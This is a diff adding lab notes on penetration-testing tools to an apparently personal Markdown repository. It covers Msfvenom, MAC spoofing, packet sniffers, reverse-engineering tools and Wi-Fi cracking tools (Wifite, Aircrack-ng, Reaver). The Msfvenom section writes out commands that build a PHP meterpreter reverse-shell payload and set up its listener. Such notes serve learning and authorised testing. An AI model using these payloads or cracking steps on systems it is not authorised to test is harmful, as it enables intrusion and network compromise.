@@ -290,6 +290,183 @@ Searchsploit simplifies the process of finding and accessing publicly available 
 
 ***
 
+## Msfvenom
+
+Msfvenom is a powerful tool within the Metasploit framework used for creating custom malware payloads and shellcode. 
+
+Msfvenom simplifies the process of creating malicious payloads, providing flexibility in payload types, encoding, and output formats for use in penetration testing and ethical hacking scenarios. 
+
+`msfvenom -p php/meterpreter/reverse_tcp lhost=192.168.232.126 lport=9999 > exploit.php`
+
+![Screenshot 2024-01-03 134127](https://github.com/gobi098/Cyber-Lab/assets/43345588/34c7c768-ebaa-48f0-b973-e2b829d22f81)
+![Screenshot 2024-01-03 134435](https://github.com/gobi098/Cyber-Lab/assets/43345588/8430003e-9e49-41d2-ab7d-4c0c1f19b71d)
+
+`msfconsole`
+
+![Screenshot 2024-01-03 133927](https://github.com/gobi098/Cyber-Lab/assets/43345588/aa9d7580-606a-40b2-8557-efbb698cd7f1)
+
+`set payload payload/php/meterpreter/reverse_tcp`
+
+![Screenshot 2024-01-03 133953](https://github.com/gobi098/Cyber-Lab/assets/43345588/58ddfaf6-ec9f-4e40-afcb-bb68bed098a1)
+
+`show options`
+
+![Screenshot 2024-01-03 134007](https://github.com/gobi098/Cyber-Lab/assets/43345588/7e5e9258-2738-4cea-93ef-0ea3de624bbd)
+
+`set LHOST 192.168.232.126`
+
+`set LPORT 9999`
+
+`run`
+
+![Screenshot 2024-01-03 134909](https://github.com/gobi098/Cyber-Lab/assets/43345588/5f97b7ce-a29d-4e4e-b51a-3da337d7187d)
+
+![Screenshot 2024-01-03 134058](https://github.com/gobi098/Cyber-Lab/assets/43345588/9c4d1fe0-cee7-41e6-83b7-63a5be29e9d7)
+
+***
+
+# Sniffing Tools
+
+## Macchanger
+
+Macchanger is a command-line tool used to change the Media Access Control (MAC) address of a network interface on a Unix-like system. 
+
+Macchanger allows users to modify the unique hardware identifier associated with their network card, enhancing privacy and security. 
+
+Macchanger provides options to generate random MAC addresses or set specific ones, aiding in disguising a device's identity on a network. 
+
+![Screenshot 2024-01-03 141438](https://github.com/gobi098/Cyber-Lab/assets/43345588/f9a1b185-44ba-4fb0-b79f-38ce735575c7)
+
+`-r` is used to generate random mac address
+
+![Screenshot 2024-01-03 141457](https://github.com/gobi098/Cyber-Lab/assets/43345588/0fceac6d-d322-4046-914e-e554db028522)
+
+`-s` is to show mac address
+
+![Screenshot 2024-01-03 141509](https://github.com/gobi098/Cyber-Lab/assets/43345588/2a3802a8-658c-45cb-8b85-8e99925dcd2c)
+
+`-m` is set specific mac address
+
+![Screenshot 2024-01-03 141523](https://github.com/gobi098/Cyber-Lab/assets/43345588/4fa46e25-5fcd-4f22-a27f-c90109eb6ca8)
+
+***
+
+## TCPDump
+
+Tcpdump is a command-line packet analyzer for Unix-like operating systems. 
+
+Tcpdump captures and displays network traffic in real-time or saves it to a file for later analysis. 
+
+Tcpdump allows us to inspect and troubleshoot network activity, including packet content, source and destination addresses, and protocols. 
+
+![Screenshot 2024-01-03 143507](https://github.com/gobi098/Cyber-Lab/assets/43345588/b9762cb4-c981-45c7-915e-2583e4cd36e6)
+
+![Screenshot 2024-01-03 143521](https://github.com/gobi098/Cyber-Lab/assets/43345588/56a49433-3ec9-4c71-a13f-f6b48949ecf8)
+
+***
+
+## Wireshark
+
+Wireshark is a network protocol analyzer that captures and inspects data traveling over a network in real-time. 
+
+Wireshark allows users to examine packet details, decode protocols, and analyze network traffic comprehensively. 
+
+Wireshark is a powerful tool for troubleshooting network issues, identifying security threats, and understanding communication patterns. 
+
+
+***
+
+# Reverse Engineering Tools
+
+## NASM 
+
+NASM (Netwide Assembler) is a assembly language compiler used for x86 and x86-64 architectures. 
+
+NASM allows developers to write low-level, efficient code that directly corresponds to machine instructions. 
+
+NASM is known for its clear syntax and flexibility, enabling programmers to create high-performance programs and system-level applications. 
+
+`Test.asm`
+
+![Screenshot 2024-01-03 152438](https://github.com/gobi098/Cyber-Lab/assets/43345588/345ea876-9d5a-4db9-a6e0-8a392f042cb2)
+
+![Screenshot 2024-01-03 151431](https://github.com/gobi098/Cyber-Lab/assets/43345588/66777848-b98c-46f9-a4f2-d5038820758d)
+
+***
+
+## Radare2
+
+Radare2 is a open-source framework for reverse engineering and binary analysis. 
+
+Radare2 provides a set of command-line tools and a rich graphical user interface for disassembling, debugging, and analyzing binaries. 
+
+Radare2 supports multiple architectures and file formats, making it versatile for examining executables, firmware, and malware. 
+
+![Screenshot 2024-01-03 150718](https://github.com/gobi098/Cyber-Lab/assets/43345588/97992e64-362d-42b0-87c3-a3564ff26ad4)
+
+![Screenshot 2024-01-03 151141](https://github.com/gobi098/Cyber-Lab/assets/43345588/a011cbf2-aff5-47ed-a0f7-977790083c4e)
+
+***
+
+## Clang
+
+Clang is a compiler front end for the C, C++, and Objective-C programming languages. 
+
+Clang is known for its high-performance and efficient compilation process.  
+
+Clang provides advanced static analysis and error-checking capabilities, making it a popular choice for software development. 
+
+Clang supports multiple platforms and aims to deliver fast and reliable code generation. 
+
+![Screenshot 2024-01-03 154222](https://github.com/gobi098/Cyber-Lab/assets/43345588/4dba24db-03b9-46e7-bd66-3972ad6d5be2)
+
+***
+
+# Wireless Attacks
+
+##Wifite
+
+Wifite is a Python script designed for automated wireless auditing. 
+
+Wifite streamlines the process of cracking WEP, WPA, and WPS encrypted Wi-Fi networks, automating the selection of attack techniques. 
+
+Wifite leverages tools like Aircrack-ng and Reaver, offering an easy-to-use interface for security professionals and ethical hackers. 
+
+Wifite can target multiple networks simultaneously, supports custom attacks, and optimizes the cracking process for efficiency. 
+
+***
+
+## Aircrack-ng
+
+Aircrack-ng is a wireless network security tool designed for assessing and auditing Wi-Fi networks. 
+
+Aircrack-ng includes utilities for capturing packets, cracking WEP and WPA/WPA2-PSK encryption keys, and analyzing network traffic. 
+
+Aircrack-ng utilizes techniques like packet injection and dictionary attacks to discover vulnerabilities in wireless security. 
+
+Aircrack-ng supports various wireless adapters and platforms, making it versatile for different environments. 
+
+***
+
+## Reaver
+
+Reaver is a tool used for testing the security of Wi-Fi networks by exploiting weaknesses in WPS (Wi-Fi Protected Setup) implementations. 
+
+Reaver is developed to crack WPA/WPA2-PSK keys.
+
+Reaver simplifies the process of breaking into wireless networks by exploiting the vulnerability in WPS PINs.
+
+Reaver automates the brute-force attack on the WPS PIN, attempting multiple combinations until the correct one is found. 
+
+Reaver is effective against poorly configured routers that have WPS enabled. 
+
+***
+
+
+
+
+
+
 
 
 
